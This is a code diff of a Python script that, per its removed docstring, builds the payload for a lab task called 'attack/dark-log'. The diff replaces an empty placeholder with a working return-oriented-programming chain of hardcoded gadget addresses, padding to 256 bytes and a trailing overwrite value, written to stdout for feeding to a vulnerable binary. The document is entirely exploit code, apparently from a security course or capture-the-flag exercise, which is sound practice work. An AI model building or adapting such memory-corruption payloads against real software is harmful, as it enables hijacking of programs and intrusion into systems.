@@ -1,10 +1,30 @@
 #!/usr/bin/env python3
-"""Task 4: build the payload for attack/dark-log.
-
-TODO: replace the empty payload with the bytes required by the lab.
-"""
 import sys
 
-payload = b""
+def p64(value):
+    return value.to_bytes(8, byteorder="little")
+
+rop = [
+    0x40189a,
+    0,
+    1,
+    0x602028,
+    0x4018c8,
+    0x41,
+    0,
+    0x401880,
+    0,
+    0,
+    0,
+    0,
+    0,
+    0,
+    0,
+    0x4018b0,
+]
+
+payload = b"".join(p64(x) for x in rop)
+payload += b"B" * (256 - len(payload))
+payload += p64(200)[:4]
 
 sys.stdout.buffer.write(payload)
